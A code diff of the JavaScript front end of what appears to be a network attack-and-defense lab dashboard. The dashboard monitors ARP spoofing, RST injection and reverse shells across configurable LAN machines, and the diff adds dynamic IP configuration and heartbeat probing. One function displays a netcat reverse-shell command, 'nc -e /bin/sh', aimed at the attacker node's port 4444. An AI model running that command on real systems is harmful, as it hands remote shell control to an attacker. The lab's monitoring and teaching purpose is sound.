@@ -27,21 +27,26 @@ const state = {
   warningTimer: null,
   rstBannerTimer: null,
   synPeak: 0,
+  nodes: {
+    client: '--.--.--.--',
+    target: '--.--.--.--',
+    attacker: '--.--.--.--',
+    monitor: '--.--.--.--',
+  },
+  lanConfig: null,
+  lanHeartbeat: null,
+  detectedMonitorIps: [],
   networkState: {
     mitm_active: false,
-    arp_table: [
-      { ip: '172.20.0.10', mac: '02:42:ac:14:00:0a', expected_mac: '02:42:ac:14:00:0a', iface: 'eth0', role: 'CLIENT', spoofed: false },
-      { ip: '172.20.0.20', mac: '02:42:ac:14:00:14', expected_mac: '02:42:ac:14:00:14', iface: 'eth0', role: 'TARGET_SERVER', spoofed: false },
-      { ip: '172.20.0.66', mac: '02:42:ac:14:00:42', expected_mac: '02:42:ac:14:00:42', iface: 'eth0', role: 'HACKER', spoofed: false },
-    ],
+    arp_table: [],
     sniffed_packets: [],
     rst_injection: {
       active: false,
       disrupted_sessions: 0,
       last_rst_at: null,
       last_seq_num: null,
-      victim_ip: '172.20.0.10',
-      target_ip: '172.20.0.20',
+      victim_ip: '--.--.--.--',
+      target_ip: '--.--.--.--',
     },
     syn_history: Array(16).fill(0),
   },
@@ -73,8 +78,8 @@ const state = {
       active: false,
       spawned_at: null,
       shell_cmd: null,
-      server_ip: '172.20.0.20',
-      hacker_ip: '172.20.0.66',
+      server_ip: '--.--.--.--',
+      hacker_ip: '--.--.--.--',
       hacker_port: 4444,
       pid: null,
     },
@@ -173,9 +178,18 @@ function initSocket() {
     updateDefenseUI(data.defense_l3_state, data.defense_layers, data.current_state);
     state.attackEvents = data.attack_events || [];
     renderAttackEvents();
-    for (const [node, ip] of Object.entries(data.nodes || {})) {
-      const element = document.querySelector(`#node-${node === 'target' ? 'server' : node === 'attacker' ? 'hacker' : node} .node-ip`);
-      if (element) element.textContent = ip;
+    if (data.nodes) {
+      applyNodesToTopology(data.nodes);
+    }
+    if (data.lan_config) {
+      applyLanConfigUpdate({
+        lan_config: data.lan_config,
+        nodes: data.nodes,
+        detected_monitor_ips: data.detected_monitor_ips,
+      });
+    }
+    if (data.lan_heartbeat) {
+      updateLanHeartbeatUI(data.lan_heartbeat);
     }
     if (data.metrics) {
       updateMetricsUI(data.metrics);
@@ -189,6 +203,15 @@ function initSocket() {
     if (data.kill_chain) {
       updateKillChainUI(data.kill_chain);
     }
+  });
+
+  // Nhận cập nhật cấu hình động & Heartbeat 3 máy LAN thật (F1-T1)
+  state.socket.on('LAN_CONFIG_UPDATE', (payload) => {
+    applyLanConfigUpdate(payload);
+  });
+
+  state.socket.on('LAN_HEARTBEAT_UPDATE', (snapshot) => {
+    updateLanHeartbeatUI(snapshot);
   });
 
   // Nhận bản tin Telemetry thời gian thực từ Target App (W6-T1: Gom nhóm sự kiện rAF Throttling chống đơ trình duyệt)
@@ -246,7 +269,7 @@ function initSocket() {
         is_suspicious: true,
         attack_tag: mappedTag,
         status_code: p.result && p.result.outcome === 'BLOCKED' ? 403 : 200,
-        client_ip: event.source_ip || '172.30.44.66',
+        client_ip: event.source_ip || state.nodes.attacker || '--.--.--.--',
         endpoint: `[ATTACKER ${event.scenario}] ${p.stage || p.state || p.type || event.event_type}`,
       });
     }
@@ -856,11 +879,11 @@ function updateOsL7StateUI(osState) {
   if (revShell.active) {
     if (revBadge) revBadge.classList.remove('hidden');
     if (serverNode) serverNode.classList.add('compromised');
-    if (serverStatus) serverStatus.textContent = `🐚 REVERSE SHELL -> ${revShell.hacker_ip || '172.20.0.66'}:${revShell.hacker_port || 4444}`;
+    if (serverStatus) serverStatus.textContent = `🐚 REVERSE SHELL -> ${revShell.hacker_ip || state.nodes.attacker}:${revShell.hacker_port || 4444}`;
   } else {
     if (revBadge) revBadge.classList.add('hidden');
     if (serverNode) serverNode.classList.remove('compromised');
-    if (serverStatus) serverStatus.textContent = 'ONLINE (PORT 8000)';
+    if (serverStatus) serverStatus.textContent = formatTargetOnlineLabel();
   }
 
   renderProcessTree(state.osL7State.pstree, revShell);
@@ -2235,7 +2258,45 @@ function initEventListeners() {
 
   // Đóng Modal Inspector
   document.getElementById('btn-close-modal').addEventListener('click', closeModal);
-  document.querySelector('.modal-backdrop').addEventListener('click', closeModal);
+  const inspectorBackdrop = document.querySelector('#inspector-modal .modal-backdrop');
+  if (inspectorBackdrop) inspectorBackdrop.addEventListener('click', closeModal);
+
+  // F1-T1: Sự kiện thanh LAN Heartbeat & Modal Cấu hình Động 3 Máy LAN
+  const openLanCfgBtn = document.getElementById('btn-open-lan-config');
+  if (openLanCfgBtn) openLanCfgBtn.addEventListener('click', openLanConfigModal);
+
+  ['lan-pill-target', 'lan-pill-attacker', 'lan-pill-monitor'].forEach((id) => {
+    const el = document.getElementById(id);
+    if (el) el.addEventListener('click', openLanConfigModal);
+  });
+
+  const closeLanBtn = document.getElementById('btn-close-lan-modal');
+  if (closeLanBtn) closeLanBtn.addEventListener('click', closeLanConfigModal);
+  const lanBackdrop = document.querySelector('#lan-config-modal .modal-backdrop');
+  if (lanBackdrop) lanBackdrop.addEventListener('click', closeLanConfigModal);
+
+  const probeBtn = document.getElementById('btn-lan-probe');
+  if (probeBtn) probeBtn.addEventListener('click', triggerLanProbe);
+  const modalProbeBtn = document.getElementById('btn-lan-modal-probe');
+  if (modalProbeBtn) modalProbeBtn.addEventListener('click', triggerLanProbe);
+
+  const lanForm = document.getElementById('lan-config-form');
+  if (lanForm) lanForm.addEventListener('submit', submitLanConfigForm);
+
+  // Đồng bộ nhanh URL khi người dùng sửa IP Target / Attacker trong form
+  const targetIpInput = document.getElementById('lan-input-target-ip');
+  if (targetIpInput) {
+    targetIpInput.addEventListener('blur', () => {
+      syncHostIntoUrlInput('lan-input-target-ip', 'lan-input-target-url', 18000);
+      syncHostIntoUrlInput('lan-input-target-ip', 'lan-input-target-agent-url', 18080);
+    });
+  }
+  const attackerIpInput = document.getElementById('lan-input-attacker-ip');
+  if (attackerIpInput) {
+    attackerIpInput.addEventListener('blur', () => {
+      syncHostIntoUrlInput('lan-input-attacker-ip', 'lan-input-attacker-url', 19090);
+    });
+  }
 }
 
 async function restoreCleanOs() {
@@ -2522,4 +2583,366 @@ function showResetToastBanner(summary, message) {
   state.resetToastTimer = setTimeout(() => {
     banner.classList.add('hidden');
   }, 8000);
+}
+
+// ==========================================
+// 8. F1-T1: 3-MACHINE REAL LAN HEARTBEAT & DYNAMIC ENDPOINT CONFIG
+// ==========================================
+function formatTargetOnlineLabel() {
+  const targetUrl = state.lanConfig && state.lanConfig.endpoints && state.lanConfig.endpoints.target_app_url;
+  const targetMachine = state.lanHeartbeat && state.lanHeartbeat.machines && state.lanHeartbeat.machines.target;
+  let portLabel = '18000';
+  if (targetUrl) {
+    try {
+      const parsed = new URL(targetUrl);
+      portLabel = parsed.port || (parsed.protocol === 'https:' ? '443' : '80');
+    } catch {
+      // keep default
+    }
+  }
+  if (targetMachine && targetMachine.status === 'OFFLINE') {
+    return `OFFLINE (:${portLabel})`;
+  }
+  if (targetMachine && targetMachine.status === 'DEGRADED') {
+    return `DEGRADED (:${portLabel})`;
+  }
+  return `ONLINE (:${portLabel})`;
+}
+
+function applyNodesToTopology(nodes) {
+  if (!nodes || typeof nodes !== 'object') return;
+  state.nodes = {
+    ...state.nodes,
+    ...nodes,
+  };
+  const mapping = {
+    client: '#node-client .node-ip',
+    target: '#node-server .node-ip',
+    attacker: '#node-hacker .node-ip',
+  };
+  for (const [key, selector] of Object.entries(mapping)) {
+    const el = document.querySelector(selector);
+    if (el && state.nodes[key]) {
+      el.textContent = state.nodes[key];
+    }
+  }
+  const revCmdEl = document.getElementById('revshell-cmd-value');
+  if (revCmdEl && !state.osL7State.reverse_shell.active && state.nodes.attacker) {
+    revCmdEl.textContent = `nc -e /bin/sh ${state.nodes.attacker} 4444`;
+  }
+  if (!state.osL7State.reverse_shell.active) {
+    const serverStatus = document.getElementById('server-status');
+    if (serverStatus) serverStatus.textContent = formatTargetOnlineLabel();
+  }
+}
+
+function applyLanConfigUpdate(payload) {
+  if (!payload) return;
+  if (payload.lan_config) {
+    state.lanConfig = payload.lan_config;
+  }
+  if (Array.isArray(payload.detected_monitor_ips)) {
+    state.detectedMonitorIps = payload.detected_monitor_ips;
+  }
+  if (payload.nodes) {
+    applyNodesToTopology(payload.nodes);
+  } else if (state.lanConfig && state.lanConfig.endpoints) {
+    const ep = state.lanConfig.endpoints;
+    applyNodesToTopology({
+      client: ep.client_ip,
+      target: ep.target_ip,
+      attacker: ep.attacker_ip,
+      monitor: ep.monitor_ip,
+    });
+  }
+
+  const modeBadge = document.getElementById('lan-mode-badge');
+  if (modeBadge && state.lanConfig) {
+    modeBadge.textContent = (state.lanConfig.deployment_mode || 'lan-3-machines').toUpperCase();
+  }
+
+  // Cập nhật IP ngay trên thanh Heartbeat Strip
+  if (state.lanConfig && state.lanConfig.endpoints) {
+    const ep = state.lanConfig.endpoints;
+    const ipTarget = document.getElementById('lan-ip-target');
+    const ipAttacker = document.getElementById('lan-ip-attacker');
+    const ipMonitor = document.getElementById('lan-ip-monitor');
+    if (ipTarget) ipTarget.textContent = ep.target_ip;
+    if (ipAttacker) ipAttacker.textContent = ep.attacker_ip;
+    if (ipMonitor) ipMonitor.textContent = `${ep.monitor_ip}:${ep.monitor_port}`;
+  }
+
+  const modal = document.getElementById('lan-config-modal');
+  if (modal && !modal.classList.contains('hidden')) {
+    populateLanConfigForm();
+  }
+}
+
+function updateLanHeartbeatUI(snapshot) {
+  if (!snapshot || !snapshot.machines) return;
+  state.lanHeartbeat = snapshot;
+  if (Array.isArray(snapshot.detected_monitor_ips)) {
+    state.detectedMonitorIps = snapshot.detected_monitor_ips;
+  }
+
+  const modeBadge = document.getElementById('lan-mode-badge');
+  if (modeBadge && snapshot.deployment_mode) {
+    modeBadge.textContent = snapshot.deployment_mode.toUpperCase();
+  }
+
+  for (const id of ['target', 'attacker', 'monitor']) {
+    const m = snapshot.machines[id];
+    if (!m) continue;
+    const statusClass = (m.status || 'UNKNOWN').toLowerCase();
+    const led = document.getElementById(`lan-led-${id}`);
+    const ipEl = document.getElementById(`lan-ip-${id}`);
+    const statusEl = document.getElementById(`lan-status-${id}`);
+    const rttEl = document.getElementById(`lan-rtt-${id}`);
+
+    if (led) led.className = `lan-led ${statusClass}`;
+    if (ipEl) {
+      ipEl.textContent =
+        id === 'monitor' && state.lanConfig && state.lanConfig.endpoints
+          ? `${m.ip}:${state.lanConfig.endpoints.monitor_port}`
+          : m.ip;
+    }
+    if (statusEl) {
+      statusEl.className = `lan-stat-badge ${statusClass}`;
+      statusEl.textContent = m.status || 'UNKNOWN';
+    }
+    if (rttEl) {
+      if (id === 'monitor') {
+        rttEl.textContent = 'WHITELIST';
+      } else {
+        rttEl.textContent = typeof m.rtt_ms === 'number' ? `${m.rtt_ms} ms` : '-- ms';
+      }
+    }
+  }
+
+  // Cập nhật trạng thái node trên Topology Canvas theo sức khỏe LAN thật
+  if (!state.osL7State.reverse_shell.active) {
+    const serverStatus = document.getElementById('server-status');
+    if (serverStatus) serverStatus.textContent = formatTargetOnlineLabel();
+  }
+  const hackerStatus = document.getElementById('hacker-status');
+  const attackerMachine = snapshot.machines.attacker;
+  if (hackerStatus && attackerMachine) {
+    hackerStatus.textContent =
+      attackerMachine.status === 'ONLINE'
+        ? 'ONLINE (READY)'
+        : attackerMachine.status === 'DEGRADED'
+          ? 'DEGRADED'
+          : 'OFFLINE / STANDBY';
+  }
+
+  renderLanHealthCards(snapshot);
+}
+
+function renderLanHealthCards(snapshot) {
+  const wrap = document.getElementById('lan-health-table-wrap');
+  const lastProbeEl = document.getElementById('lan-last-probe-time');
+  if (!wrap || !snapshot || !snapshot.machines) return;
+
+  if (lastProbeEl && snapshot.updated_at) {
+    lastProbeEl.textContent = `Cập nhật: ${new Date(snapshot.updated_at).toLocaleTimeString()}`;
+  }
+
+  const order = ['target', 'attacker', 'monitor'];
+  wrap.innerHTML = order
+    .map((key) => {
+      const m = snapshot.machines[key];
+      if (!m) return '';
+      const cls = (m.status || 'UNKNOWN').toLowerCase();
+      const rttText = typeof m.rtt_ms === 'number' ? `${m.rtt_ms} ms` : '--';
+      const servicesHtml = (m.services || [])
+        .map((svc) => {
+          const sCls = (svc.status || 'UNKNOWN').toLowerCase();
+          return `
+            <div class="lan-subservice-row">
+              <div>
+                <div class="lan-subservice-name">${escapeHtml(svc.name)}</div>
+                ${svc.detail ? `<div class="lan-subservice-detail">${escapeHtml(truncate(svc.detail, 42))}</div>` : ''}
+              </div>
+              <span class="lan-stat-badge ${sCls}">${escapeHtml(svc.status)}</span>
+            </div>
+          `;
+        })
+        .join('');
+
+      return `
+        <div class="lan-health-card">
+          <div class="lan-health-card-head">
+            <span class="lan-health-card-title">${escapeHtml(m.machine_label)}</span>
+            <span class="lan-stat-badge ${cls}">${escapeHtml(m.status)} · ${rttText}</span>
+          </div>
+          <div class="lan-health-card-ep">${escapeHtml(m.endpoint)}</div>
+          <div class="lan-subservice-list">${servicesHtml}</div>
+        </div>
+      `;
+    })
+    .join('');
+}
+
+function populateLanConfigForm() {
+  const cfg = state.lanConfig;
+  if (!cfg || !cfg.endpoints) return;
+  const ep = cfg.endpoints;
+
+  const setVal = (id, value) => {
+    const el = document.getElementById(id);
+    if (el) el.value = value ?? '';
+  };
+
+  setVal('lan-input-mode', cfg.deployment_mode || 'lan-3-machines');
+  setVal('lan-input-monitor-ip', ep.monitor_ip);
+  setVal('lan-input-target-ip', ep.target_ip);
+  setVal('lan-input-target-url', ep.target_app_url);
+  setVal('lan-input-target-agent-url', ep.target_agent_url);
+  setVal('lan-input-client-ip', ep.client_ip);
+  setVal('lan-input-attacker-ip', ep.attacker_ip);
+  setVal('lan-input-attacker-url', ep.attacker_url);
+
+  const srcBadge = document.getElementById('lan-config-source-badge');
+  if (srcBadge) {
+    srcBadge.textContent = `SOURCE: ${(cfg.config_source || 'env').toUpperCase()}`;
+  }
+
+  const wlEl = document.getElementById('lan-whitelist-display');
+  if (wlEl) {
+    wlEl.textContent = (ep.whitelist_ips || []).join(', ');
+  }
+
+  const chipsWrap = document.getElementById('lan-detected-ip-chips');
+  if (chipsWrap) {
+    chipsWrap.replaceChildren();
+    for (const ip of state.detectedMonitorIps || []) {
+      const btn = document.createElement('button');
+      btn.type = 'button';
+      btn.className = 'lan-ip-chip';
+      btn.textContent = ip;
+      btn.title = 'Click để áp dụng IP này cho Máy 3 (Monitor) & Client mặc định';
+      btn.addEventListener('click', () => {
+        setVal('lan-input-monitor-ip', ip);
+        setVal('lan-input-client-ip', ip);
+      });
+      chipsWrap.appendChild(btn);
+    }
+  }
+}
+
+function showLanFeedback(message, isError = false) {
+  const box = document.getElementById('lan-config-feedback');
+  if (!box) return;
+  box.textContent = message;
+  box.className = `lan-config-feedback ${isError ? 'is-error' : 'is-success'}`;
+}
+
+async function openLanConfigModal() {
+  const modal = document.getElementById('lan-config-modal');
+  if (!modal) return;
+  const feedback = document.getElementById('lan-config-feedback');
+  if (feedback) feedback.classList.add('hidden');
+  modal.classList.remove('hidden');
+
+  try {
+    const [cfgRes, statusRes] = await Promise.all([
+      fetch('/api/lan/config'),
+      fetch('/api/lan/status'),
+    ]);
+    if (cfgRes.ok) {
+      const cfgData = await cfgRes.json();
+      applyLanConfigUpdate(cfgData);
+    }
+    if (statusRes.ok) {
+      const stData = await statusRes.json();
+      if (stData.heartbeat) updateLanHeartbeatUI(stData.heartbeat);
+    }
+  } catch {
+    // Fallback dùng state hiện có trong bộ nhớ
+  }
+  populateLanConfigForm();
+  if (state.lanHeartbeat) renderLanHealthCards(state.lanHeartbeat);
+}
+
+function closeLanConfigModal() {
+  const modal = document.getElementById('lan-config-modal');
+  if (modal) modal.classList.add('hidden');
+}
+
+function syncHostIntoUrlInput(ipInputId, urlInputId, defaultPort) {
+  const ipEl = document.getElementById(ipInputId);
+  const urlEl = document.getElementById(urlInputId);
+  if (!ipEl || !urlEl) return;
+  const ip = ipEl.value.trim();
+  if (!ip) return;
+  try {
+    const parsed = new URL(urlEl.value.trim() || `http://${ip}:${defaultPort}`);
+    const port = parsed.port ? `:${parsed.port}` : `:${defaultPort}`;
+    urlEl.value = `${parsed.protocol}//${ip}${port}`;
+  } catch {
+    urlEl.value = `http://${ip}:${defaultPort}`;
+  }
+}
+
+async function triggerLanProbe() {
+  const btns = [
+    document.getElementById('btn-lan-probe'),
+    document.getElementById('btn-lan-modal-probe'),
+  ].filter(Boolean);
+  btns.forEach((b) => {
+    b.disabled = true;
+    b.dataset.prevText = b.textContent;
+    b.textContent = 'PROBING...';
+  });
+  try {
+    const res = await fetch('/api/lan/probe', { method: 'POST' });
+    const data = await res.json();
+    if (res.ok && data.heartbeat) {
+      updateLanHeartbeatUI(data.heartbeat);
+      showLanFeedback('Đã kiểm tra kết nối tới Máy 1 (Target) & Máy 2 (Attacker) thành công.');
+    }
+  } catch (err) {
+    showLanFeedback(`Không thể probe kết nối LAN: ${err.message}`, true);
+  } finally {
+    btns.forEach((b) => {
+      b.disabled = false;
+      if (b.dataset.prevText) b.textContent = b.dataset.prevText;
+    });
+  }
+}
+
+async function submitLanConfigForm(event) {
+  event.preventDefault();
+  const saveBtn = document.getElementById('btn-lan-save');
+  if (saveBtn) saveBtn.disabled = true;
+
+  const payload = {
+    deployment_mode: document.getElementById('lan-input-mode')?.value,
+    monitor_ip: document.getElementById('lan-input-monitor-ip')?.value.trim(),
+    target_ip: document.getElementById('lan-input-target-ip')?.value.trim(),
+    target_app_url: document.getElementById('lan-input-target-url')?.value.trim(),
+    target_agent_url: document.getElementById('lan-input-target-agent-url')?.value.trim(),
+    client_ip: document.getElementById('lan-input-client-ip')?.value.trim(),
+    attacker_ip: document.getElementById('lan-input-attacker-ip')?.value.trim(),
+    attacker_url: document.getElementById('lan-input-attacker-url')?.value.trim(),
+  };
+
+  try {
+    const res = await fetch('/api/lan/config', {
+      method: 'PUT',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+    });
+    const data = await res.json();
+    if (!res.ok) {
+      throw new Error(data.message || 'Cập nhật cấu hình LAN thất bại.');
+    }
+    applyLanConfigUpdate(data);
+    showLanFeedback('Đã lưu & áp dụng cấu hình IP LAN 3 máy (đã đồng bộ sang TargetDefense & Heartbeat).');
+    await triggerLanProbe();
+  } catch (err) {
+    showLanFeedback(err.message || 'Lỗi khi lưu cấu hình LAN.', true);
+  } finally {
+    if (saveBtn) saveBtn.disabled = false;
+  }
 }
